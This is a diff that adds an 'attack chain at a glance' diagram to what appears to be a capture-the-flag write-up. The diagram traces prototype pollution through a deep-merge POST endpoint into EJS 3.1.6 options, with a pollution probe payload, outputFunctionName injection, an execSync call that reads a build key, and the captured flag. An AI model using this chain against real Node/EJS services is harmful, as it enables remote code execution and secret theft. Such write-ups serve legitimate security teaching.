@@ -49,6 +49,24 @@ no handout and no credentials, the entire surface was two unauthenticated POST e
 health check, so everything had to be learned from the endpoints' own error messages and timing
 behaviour.
 
+## Attack chain at a glance
+
+```text
+ [1] POST /api/report/profile       deep merge into live report state
+      │  hand-written merge recurses on "__proto__"  →  Object.prototype
+      ▼
+ [2] ejs.render(template, {}, opts) called with opts = {}
+      │  EJS 3.1.6 reads every option THROUGH THE PROTOTYPE CHAIN
+      ▼
+ [3] Pollution probe              {"__proto__":{"cache":true}}
+      │  → "cache option requires a filename" (reversible engine fingerprint)
+      │  avoid Object.prototype.toString as a canary — qs calls it → 500
+      ▼
+ [4] outputFunctionName injected    var <name> = __append; lands inside the compiled function
+      └─▶ execSync("cat /opt/app/attestation/build.key")
+          FLAG{9f3c1a7e0d5b48627ea1c4f0b6d29e3a}
+```
+
 ## Reconnaissance
 
 1. Port scan and route map.
